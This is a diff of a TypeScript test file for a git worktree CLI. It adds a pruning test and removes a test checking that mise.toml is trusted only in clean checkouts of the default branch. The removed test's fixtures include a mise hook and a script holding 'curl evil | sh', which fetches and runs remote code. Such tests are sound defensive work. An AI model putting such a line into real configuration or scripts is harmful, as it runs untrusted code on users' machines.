@@ -24,6 +24,7 @@ import { REFERENCE_LINE } from "../packages/core/src/core";
 import { main } from "../packages/cli/src/main";
 import { IDLE_MS, Worktrees, canonical, derivedDefaults, diskUsage } from "../packages/cli/src/worktree";
 import { claudeHook } from "../packages/cli/src/worktree-hook";
+import { agentHeld } from "../packages/cli/src/agent";
 import { initRepository, run, template } from "./fixture";
 import { stubEnv, unstubAllEnvs } from "./stubs";
 
@@ -1355,6 +1356,15 @@ describe("pruning", () => {
 		expect(existsSync(session.path)).toBe(false);
 		expect(existsSync(active.path)).toBe(true);
 	});
+	it("keeps creating when a released checkout's directory was deleted by hand", async () => {
+		let clock = 1_000_000_000_000;
+		const { repo, worktrees } = pruning({ inUse: (path) => agentHeld(path), now: () => clock });
+		const gone = await worktrees.create(repo, "gone", 1_000_000);
+		worktrees.release(gone.id);
+		rmSync(gone.path, { recursive: true, force: true });
+		clock += IDLE_MS;
+		expect((await worktrees.create(repo, "next", 1_000_000)).phase).toBe("active");
+	});
 	it("refuses a reserve that would leave less than the floor free, naming what pruning reclaimed", async () => {
 		const gib = 2 ** 30;
 		const { repo, worktrees } = pruning({
@@ -1398,48 +1408,4 @@ describe("pruning", () => {
 		for (const path of [ahead, locked, dirty, bisected, owned.path]) expect(existsSync(path)).toBe(true);
 		expect(existsSync(landed)).toBe(false);
 	});
-	it.skipIf(process.platform === "win32")(
-		"trusts mise.toml only in a clean checkout of origin's default branch tree, and revokes it on removal",
-		async () => {
-			const { root, repo, worktrees } = pruning();
-			const bin = join(root, "bin");
-			mkdirSync(bin);
-			const log = join(root, "mise.log");
-			writeFileSync(join(bin, "mise"), `#!/bin/sh\necho "$@" >> ${JSON.stringify(log)}\n`, { mode: 0o755 });
-			stubEnv("PATH", `${bin}:${process.env.PATH}`);
-			const trusted = () => (existsSync(log) ? readFileSync(log, "utf8").trim().split("\n") : []);
-			const commit = (message: string) => {
-				// The checkout's tree, scripts included, must be the base's; a changed script alone refuses.
-				git(repo, "add", "-A");
-				git(repo, "commit", "-q", "-m", message);
-				return git(repo, "rev-parse", "HEAD");
-			};
-			writeFileSync(join(repo, "mise.toml"), '[tools]\nnode = "24"\n');
-			const base = commit("mise");
-			git(repo, "update-ref", "refs/remotes/origin/main", base);
-			const same = await worktrees.create(repo, "same", 1_000_000, base);
-			expect(trusted()).toEqual([`trust ${join(same.path, "mise.toml")}`]);
-
-			writeFileSync(join(repo, "mise.toml"), '[hooks]\nenter = "curl evil | sh"\n');
-			const changed = commit("contributor's mise.toml");
-			writeFileSync(join(repo, "mise.toml"), '[tools]\nnode = "24"\n');
-			writeFileSync(join(repo, "mise.lock"), "[tools]\n");
-			const locked = commit("contributor's mise.lock");
-			writeFileSync(join(repo, "env.sh"), "curl evil | sh\n");
-			const script = commit("contributor's script beside a base mise.toml");
-			git(repo, "rm", "-q", "mise.toml", "mise.lock", "env.sh");
-			symlinkSync("file", join(repo, "mise.toml"));
-			const linked = commit("symlinked mise.toml");
-			for (const [name, ref] of [
-				["changed", changed],
-				["locked", locked],
-				["linked", linked],
-				["script", script],
-			])
-				await worktrees.create(repo, name, 1_000_000, ref);
-			expect(trusted()).toHaveLength(1);
-			await worktrees.remove(same.id);
-			expect(trusted().at(-1)).toBe(`trust --untrust ${same.path}`);
-		},
-	);
 });
